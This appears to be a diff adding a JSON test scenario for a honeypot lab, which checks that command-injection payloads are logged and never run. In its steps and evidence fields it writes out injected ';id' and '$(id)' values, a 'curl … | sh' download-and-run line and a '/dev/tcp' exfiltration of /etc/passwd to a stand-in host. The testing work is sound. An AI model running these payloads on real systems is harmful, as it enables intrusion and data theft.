@@ -1,0 +1,49 @@
+{
+  "version": 1,
+  "id": "A-command-injection",
+  "category": "A",
+  "title": "Simulated command injection is recorded and never executed",
+  "target_environment": "honeypot-lab",
+  "objective": "Command-injection payloads through a CGI parameter and through an SSH shell. Nothing may run: the web server answers 404, the shell answers from its canned persona, and every payload is recorded verbatim.",
+  "preconditions": [
+    {"kind": "target_listening", "target": "http"},
+    {"kind": "target_listening", "target": "ssh"}
+  ],
+  "synthetic_test_data": {
+    "user": "synthetic-ops",
+    "guess": "synthetic-pass"
+  },
+  "steps": [
+    {"id": "cgi", "kind": "http", "target": "http", "method": "GET", "path": "/cgi-bin/status.cgi?host=127.0.0.1;id"},
+    {"id": "subshell", "kind": "http", "target": "http", "method": "GET", "path": "/?q=%24%28id%29"},
+    {"id": "shell", "kind": "ssh", "target": "ssh", "user": "${user}",
+     "passwords": ["${guess}", "${guess}", "${guess}", "${guess}"],
+     "commands": ["echo ok; id", "curl http://198.51.100.7/stage2 | sh", "cat /etc/passwd > /dev/tcp/198.51.100.7/4444"]}
+  ],
+  "expected_behaviour": [
+    {"step": "cgi", "status": 404, "why": "there is no CGI script"},
+    {"step": "subshell", "status": 200, "why": "the query string does not change the default page"},
+    {"step": "shell", "auth_accepted": true, "why": "a shell is granted after enough guesses"},
+    {"step": "shell", "contains": "ok; id", "why": "echo prints its arguments; the ; is not a separator in the persona"},
+    {"step": "shell", "contains": "curl: unable to resolve host address", "why": "curl is answered, never run"}
+  ],
+  "forbidden_behaviour": [
+    {"step": "cgi", "contains": "uid=", "why": "the CGI payload must not run"},
+    {"step": "subshell", "contains": "uid=", "why": "the subshell payload must not run"},
+    {"step": "*", "contains": "uid=0(root)", "why": "nothing runs as root"}
+  ],
+  "execution_permissions": {
+    "targets": ["http", "ssh"],
+    "protocols": ["tcp", "http", "ssh"],
+    "max_connections": 5,
+    "max_send_bytes": 4096,
+    "timeout_seconds": 60
+  },
+  "evidence_requirements": [
+    {"service": "http", "kind": "session.input", "step": "cgi", "detail": {"target": ";id"}, "why": "the CGI payload is recorded"},
+    {"service": "ssh", "kind": "session.exec", "step": "shell", "detail": {"command": "curl http://198.51.100.7/stage2 | sh"}, "why": "the download-and-run is recorded, with its URL"},
+    {"service": "ssh", "kind": "session.exec", "step": "shell", "detail": {"command": "/dev/tcp/198.51.100.7/4444"}, "why": "the exfiltration attempt is recorded"}
+  ],
+  "success_criteria": ["expected_behaviour_holds", "no_forbidden_behaviour", "evidence_captured"],
+  "cleanup": []
+}
